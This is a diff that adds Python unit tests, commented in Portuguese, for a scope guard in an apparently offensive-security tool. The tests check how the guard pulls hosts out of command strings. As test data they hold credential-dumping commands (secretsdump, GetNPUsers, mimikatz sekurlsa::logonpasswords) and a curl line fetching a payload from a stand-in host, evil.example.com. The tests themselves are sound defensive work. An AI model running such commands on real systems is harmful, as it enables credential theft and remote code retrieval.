@@ -84,6 +84,26 @@ def test_guard_escopo_bloqueia_antes_da_execucao():
 # --------------------------------------------------------------------------- #
 # Scope Guard - normalizacao de entradas (_HostMatcher)
 # --------------------------------------------------------------------------- #
+def test_scope_extract_hosts_ignora_nomes_de_script_fase21():
+    """secretsdump.py/GetNPUsers.py etc nao sao hosts (bug real - Fase 21)."""
+    s = Scope(["127.0.0.1"])
+    ok, motivo = s.check_command(
+        "secretsdump.py domain/user:pass@127.0.0.1")
+    assert ok, motivo
+    ok, motivo = s.check_command(
+        "GetNPUsers.py domain/ -usersfile users 127.0.0.1")
+    assert ok, motivo
+    ok, motivo = s.check_command("mimikatz.exe sekurlsa::logonpasswords")
+    assert ok, motivo
+
+
+def test_scope_extract_hosts_ainda_bloqueia_dominio_real_fase21():
+    """O filtro de extensao de script nao abre excecao para dominios reais."""
+    s = Scope(["127.0.0.1"])
+    ok, motivo = s.check_command("curl http://evil.example.com/payload.py")
+    assert not ok and "evil.example.com" in motivo
+
+
 def test_matcher_ignora_entrada_vazia():
     m = _HostMatcher(["", "   ", None])
     assert bool(m) is False
